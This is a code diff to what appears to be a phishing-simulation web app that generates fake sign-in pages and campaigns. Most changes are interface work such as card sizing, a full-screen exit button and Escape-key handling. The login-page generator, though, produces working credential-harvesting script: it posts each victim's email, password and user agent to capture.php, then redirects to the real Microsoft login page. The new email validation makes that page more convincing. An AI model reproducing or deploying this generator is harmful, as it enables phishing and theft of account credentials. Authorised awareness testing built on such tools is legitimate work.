@@ -2438,6 +2438,22 @@
                     </select>
                 </div>
 
+                <!-- Card & inputs -->
+                <div class="pw-sec">
+                    <div class="pw-sec-h">Card &amp; inputs</div>
+                    <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;">
+                        <div><label class="field-label" for="pw-card-width">Card width (px)</label><input type="number" id="pw-card-width" value="400" min="240" max="900" oninput="pwCapture()"></div>
+                        <div><label class="field-label" for="pw-card-minh">Card min-height (px) <span style="font-weight:400;color:var(--text3)">(0 = auto)</span></label><input type="number" id="pw-card-minh" value="0" min="0" max="900" oninput="pwCapture()"></div>
+                        <div><label class="field-label" for="pw-card-pad">Card padding (px) <span style="font-weight:400;color:var(--text3)">(blank = default)</span></label><input type="number" id="pw-card-pad" placeholder="40" min="0" max="80" oninput="pwCapture()"></div>
+                        <div><label class="field-label" for="pw-card-radius">Corner radius (px) <span style="font-weight:400;color:var(--text3)">(blank = default)</span></label><input type="number" id="pw-card-radius" placeholder="14" min="0" max="40" oninput="pwCapture()"></div>
+                        <div><label class="field-label" for="pw-field-size">Input field height</label>
+                            <select id="pw-field-size" onchange="pwCapture()"><option value="9">Compact</option><option value="11" selected>Normal</option><option value="14">Large</option><option value="17">Extra large</option></select>
+                        </div>
+                        <div><label class="field-label" for="pw-input-width">Input width (%)</label><input type="number" id="pw-input-width" value="100" min="40" max="100" oninput="pwCapture()"></div>
+                    </div>
+                    <label style="font-size:13px;color:var(--text2);display:flex;align-items:center;gap:8px;margin-top:12px;"><input type="checkbox" id="pw-validate" onchange="pwCapture()"> Validate email &mdash; show an error if the address is invalid</label>
+                </div>
+
                 <!-- Form -->
                 <div class="pw-sec">
                     <div class="pw-sec-h">Form</div>
@@ -3313,6 +3329,9 @@
     </div>
 </div>
 
+<!-- Always-visible escape hatch for full-screen preview panels -->
+<button id="fs-exit-btn" onclick="exitAnyFullscreen()" style="display:none;position:fixed;top:12px;right:14px;z-index:10050;background:#111827;color:#fff;border:1px solid rgba(255,255,255,.25);border-radius:8px;padding:8px 14px;font-size:13px;font-weight:600;cursor:pointer;box-shadow:0 4px 16px rgba(0,0,0,.4);">&#10005; Exit full screen <span style="opacity:.7;font-weight:400;">(Esc)</span></button>
+
 <!-- ═══════════════════════════════════════════
      BASE64 IMAGE CONVERTER (Tools)
 ═══════════════════════════════════════════ -->
@@ -3801,7 +3820,7 @@
 
 // ── App version ────────────────────────────────────────────────────────────────
 // Bump on every commit so the running build can be verified against the repo.
-const APP_VERSION = '2.47.0';
+const APP_VERSION = '2.48.0';
 function renderAppVersion() {
     const nav = document.getElementById('nav-version');
     if (nav) nav.textContent = 'v' + APP_VERSION;
@@ -4585,7 +4604,20 @@ const TEMPLATES_KEY  = 'pretext_templates';
 const THEME_KEY      = 'pretext_theme';
 const FAVORITES_KEY  = 'pretext_favorites';
 
-function loadCampaigns()  { try { const a = JSON.parse(localStorage.getItem(CAMPAIGNS_KEY) || '[]'); return Array.isArray(a) ? a.map(migrateCampaign) : []; } catch { return []; } }
+function loadCampaigns()  {
+    try {
+        const raw = localStorage.getItem(CAMPAIGNS_KEY) || '[]';
+        const a = JSON.parse(raw);
+        if (!Array.isArray(a)) return [];
+        const migrated = a.map(migrateCampaign);
+        // Persist the migrated shape once, so generated uids stay STABLE across loads.
+        // (Without this, old single-item campaigns got fresh random uids every call,
+        // so per-item buttons like Edit/Behavior referenced uids that no longer existed.)
+        const after = JSON.stringify(migrated);
+        if (after !== raw) { try { localStorage.setItem(CAMPAIGNS_KEY, after); } catch (e) {} }
+        return migrated;
+    } catch { return []; }
+}
 function saveCampaigns(c) { localStorage.setItem(CAMPAIGNS_KEY, JSON.stringify(c)); }
 
 function _uid(p) { return p + Math.random().toString(36).slice(2, 8) + Date.now().toString(36).slice(-3); }
@@ -9342,13 +9374,21 @@ function renderOutlookInbox(phishData, dark) {
     </div>`;
 }
 
-// Close any open modal on Escape key
+// Close the top-most open overlay / full-screen preview on Escape (consistent everywhere).
 document.addEventListener('keydown', function(e) {
     if (e.key !== 'Escape') return;
     const isOpen = id => { const el = document.getElementById(id); return el && getComputedStyle(el).display !== 'none'; };
-    if (isOpen('email-editor-modal') && typeof closeEmailEditor === 'function') closeEmailEditor();
-    if (isOpen('email-preview-modal')) closeEmailPreview();
-    if (isOpen('login-customizer-modal')) closeLoginCustomizer();
+    // Full-screen preview panels first — they cover the view, so Escape must release them.
+    if (document.querySelector('#pw-preview-panel.pw-fs') && typeof pwToggleFullscreen === 'function') { pwToggleFullscreen(); return; }
+    if (document.querySelector('#create-preview-panel.pw-fs') && typeof createToggleFullscreen === 'function') { createToggleFullscreen(); return; }
+    // Modals, top-most first.
+    if (isOpen('save-result-modal')) { closeSaveResult(); return; }
+    if (isOpen('item-editor-modal') && typeof closeItemEditor === 'function') { closeItemEditor(); return; }
+    if (isOpen('login-behavior-modal')) { closeLoginBehavior(); return; }
+    if (isOpen('simple-html-preview') && typeof _closeSimpleHtmlPreview === 'function') { _closeSimpleHtmlPreview(); return; }
+    if (isOpen('email-editor-modal') && typeof closeEmailEditor === 'function') { closeEmailEditor(); return; }
+    if (isOpen('email-preview-modal')) { closeEmailPreview(); return; }
+    if (isOpen('login-customizer-modal')) { closeLoginCustomizer(); return; }
 });
 
 // ── Tools: shared helpers ───────────────────────────────────────────────────────
@@ -10684,6 +10724,10 @@ function insertCreateToken(tok) {
 }
 
 function createToggleFullscreen() {
+    _createToggleFullscreenImpl();
+    _syncFsExit();
+}
+function _createToggleFullscreenImpl() {
     const panel = document.getElementById('create-preview-panel'); if (!panel) return;
     const on = panel.classList.toggle('pw-fs');
     const btn = document.getElementById('create-fs-btn'); if (btn) btn.innerHTML = on ? '✕ Exit' : '⛶ Fullscreen';
@@ -11108,6 +11152,7 @@ const pwState = {
     logoFont:'Arial, Helvetica, sans-serif', logoWeight:'700', logoSize:22, logoSpacing:0.5, logoUpper:false, logoUseTheme:true,
     bgType:'solid', bgColor:'#f3f4f6', gradFrom:'#1e3a8a', gradTo:'#2563eb', gradAngle:135, bgImage:'', bgDim:35,
     theme:'#2563eb', style:'card-center',
+    cardWidth:400, cardMinH:0, cardPad:'', cardRadius:'', fieldSize:11, inputWidth:100, validate:false,
     idField:'email', flow:'single', btnText:'Sign in', btnStyle:'solid', remember:false, redirect:'https://login.microsoftonline.com/',
     forgotOn:false, forgotText:'Forgot password?',
     ssoOn:false, ssoProviders:['google','microsoft'], ssoDivider:'or',
@@ -11200,6 +11245,13 @@ function pwCapture() {
     pwState.gradFrom = pwNorm(g('pw-grad-from')) || '#1e3a8a'; pwState.gradTo = pwNorm(g('pw-grad-to')) || '#2563eb'; pwState.gradAngle = parseInt(g('pw-grad-angle'), 10) || 135;
     pwState.bgImage  = g('pw-bg-image'); pwState.bgDim = isNaN(parseInt(g('pw-bg-dim'), 10)) ? 35 : parseInt(g('pw-bg-dim'), 10);
     pwState.theme    = pwNorm(g('pw-theme')) || '#2563eb'; pwState.style = g('pw-style') || 'card-center';
+    pwState.cardWidth = parseInt(g('pw-card-width'), 10) || 400;
+    pwState.cardMinH  = parseInt(g('pw-card-minh'), 10) || 0;
+    pwState.cardPad   = g('pw-card-pad').trim();
+    pwState.cardRadius = g('pw-card-radius').trim();
+    pwState.fieldSize = parseInt(g('pw-field-size'), 10) || 11;
+    pwState.inputWidth = Math.max(40, Math.min(100, parseInt(g('pw-input-width'), 10) || 100));
+    pwState.validate = ck('pw-validate');
     pwState.idField  = g('pw-id-field') || 'email'; pwState.flow = g('pw-flow') || 'single';
     pwState.btnText  = g('pw-btn-text'); pwState.btnStyle = g('pw-btn-style') || 'solid';
     pwState.remember = ck('pw-remember'); pwState.redirect = g('pw-redirect') || 'https://login.microsoftonline.com/';
@@ -11298,6 +11350,15 @@ h1{font-size:24px;font-weight:600;margin-bottom:6px;color:#111827;}
 .pw-right .pw-card{max-width:360px;}
 @media(max-width:720px){.pw-split{flex-direction:column;}.pw-left{padding:40px 32px;}}\n`;
     }
+    // ── User card / input sizing overrides (win over the per-style rules above) ──
+    let ov = `.pw-card{max-width:${s.cardWidth || 400}px;}\n`;
+    if (s.cardMinH > 0) ov += `.pw-card{min-height:${s.cardMinH}px;}\n`;
+    if (s.cardPad !== '' && s.cardPad != null && !isNaN(parseInt(s.cardPad, 10))) ov += `.pw-card{padding:${parseInt(s.cardPad, 10)}px;}\n`;
+    if (s.cardRadius !== '' && s.cardRadius != null && !isNaN(parseInt(s.cardRadius, 10))) ov += `.pw-card{border-radius:${parseInt(s.cardRadius, 10)}px;}\n`;
+    ov += `.pw-field input{padding-top:${s.fieldSize || 11}px;padding-bottom:${s.fieldSize || 11}px;}\n`;
+    if ((s.inputWidth || 100) < 100) ov += `.pw-field input{width:${s.inputWidth}%;}\n`;
+    if (s.validate) ov += `.pw-err{color:#dc2626;font-size:12.5px;margin-top:6px;}\n`;
+    base += ov;
     return base;
 }
 
@@ -11399,7 +11460,9 @@ function pwGen(s) {
         ? `<div class="pw-extra">${s.links.filter(l => l.text).map(l => `<a href="${String(l.url || '{{.URL}}').replace(/"/g, '&quot;')}">${esc(l.text)}</a>`).join('')}</div>` : '';
     const footerHtml = pwFooterHtml(s, esc);
 
-    const fieldId = `<div class="pw-field"><label for="email">${idLabel}</label><input type="${idType}" id="email" name="email" placeholder="${esc(idPh)}" required></div>`;
+    const wantValidate = s.validate && s.idField === 'email';
+    const emailErrEl = wantValidate ? `<div id="pw-email-err" class="pw-err" style="display:none;">Please enter a valid email address.</div>` : '';
+    const fieldId = `<div class="pw-field"><label for="email">${idLabel}</label><input type="${idType}" id="email" name="email" placeholder="${esc(idPh)}" required>${emailErrEl}</div>`;
     const fieldPw = `<div class="pw-field"><label for="password">Password</label><input type="password" id="password" name="password" placeholder="Password" required></div>`;
 
     let formInner;
@@ -11413,11 +11476,15 @@ function pwGen(s) {
     const form = `<form id="login-form" class="pw-form">${formInner}</form>`;
 
     const redirect = JSON.stringify(s.redirect || 'https://login.microsoftonline.com/');
-    const script = '<' + 'script>\n(function(){\n' +
+    const _vRe = 'var _vRe=/^[^@\\s]+@[^@\\s]+\\.[^@\\s]+$/;';
+    const vSubmit = wantValidate ? 'var _vE=document.getElementById("email"),_vR=document.getElementById("pw-email-err");if(_vR&&_vE&&!_vRe.test(_vE.value)){_vR.style.display="block";_vE.focus();return;}if(_vR){_vR.style.display="none";}' : '';
+    const vInput = wantValidate ? 'var _iE=document.getElementById("email"),_iR=document.getElementById("pw-email-err");if(_iE&&_iR){_iE.addEventListener("input",function(){if(_vRe.test(_iE.value))_iR.style.display="none";});}' : '';
+    const script = '<' + 'script>\n(function(){\n' + _vRe + '\n' +
         'var form=document.getElementById("login-form");\n' +
         'var nx=document.getElementById("pw-next");\n' +
-        'if(nx){nx.addEventListener("click",function(){var em=document.getElementById("email");if(!em||!em.value){if(em)em.focus();return;}document.getElementById("pw-step-1").style.display="none";var c=document.getElementById("pw-id-chip");if(c)c.textContent=em.value;document.getElementById("pw-step-2").style.display="block";var pw=document.getElementById("password");if(pw)pw.focus();});}\n' +
-        'if(form){form.addEventListener("submit",function(e){e.preventDefault();var email=(document.getElementById("email")||{}).value||"";var password=(document.getElementById("password")||{}).value||"";fetch("capture.php",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({email:email,password:password,timestamp:new Date().toISOString(),user_agent:navigator.userAgent})}).then(function(){window.location.href=' + redirect + ';}).catch(function(){window.location.href=' + redirect + ';});});}\n' +
+        'if(nx){nx.addEventListener("click",function(){var em=document.getElementById("email");if(!em||!em.value){if(em)em.focus();return;}' + (wantValidate ? 'var _nR=document.getElementById("pw-email-err");if(_nR&&!_vRe.test(em.value)){_nR.style.display="block";em.focus();return;}if(_nR)_nR.style.display="none";' : '') + 'document.getElementById("pw-step-1").style.display="none";var c=document.getElementById("pw-id-chip");if(c)c.textContent=em.value;document.getElementById("pw-step-2").style.display="block";var pw=document.getElementById("password");if(pw)pw.focus();});}\n' +
+        vInput + '\n' +
+        'if(form){form.addEventListener("submit",function(e){e.preventDefault();' + vSubmit + 'var email=(document.getElementById("email")||{}).value||"";var password=(document.getElementById("password")||{}).value||"";fetch("capture.php",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({email:email,password:password,timestamp:new Date().toISOString(),user_agent:navigator.userAgent})}).then(function(){window.location.href=' + redirect + ';}).catch(function(){window.location.href=' + redirect + ';});});}\n' +
         '})();\n<' + '/script>';
 
     const cardBody = `${companyHtml}${heading ? `<h1>${esc(heading)}</h1>` : ''}${subtitleHtml}${form}${ssoHtml}${linksHtml}${footerHtml}`;
@@ -11477,6 +11544,17 @@ function pwToggleFullscreen() {
     const panel = document.getElementById('pw-preview-panel'); if (!panel) return;
     const on = panel.classList.toggle('pw-fs');
     const btn = document.getElementById('pw-fs-btn'); if (btn) btn.innerHTML = on ? '✕ Exit' : '⛶ Fullscreen';
+    _syncFsExit();
+}
+// Show the floating Exit button whenever any preview panel is full-screen; exit on click.
+function _syncFsExit() {
+    const anyFs = !!document.querySelector('#pw-preview-panel.pw-fs, #create-preview-panel.pw-fs');
+    const b = document.getElementById('fs-exit-btn'); if (b) b.style.display = anyFs ? 'block' : 'none';
+}
+function exitAnyFullscreen() {
+    if (document.querySelector('#pw-preview-panel.pw-fs') && typeof pwToggleFullscreen === 'function') return pwToggleFullscreen();
+    if (document.querySelector('#create-preview-panel.pw-fs') && typeof createToggleFullscreen === 'function') return createToggleFullscreen();
+    const b = document.getElementById('fs-exit-btn'); if (b) b.style.display = 'none';
 }
 
 function showPageWizard(mode) {
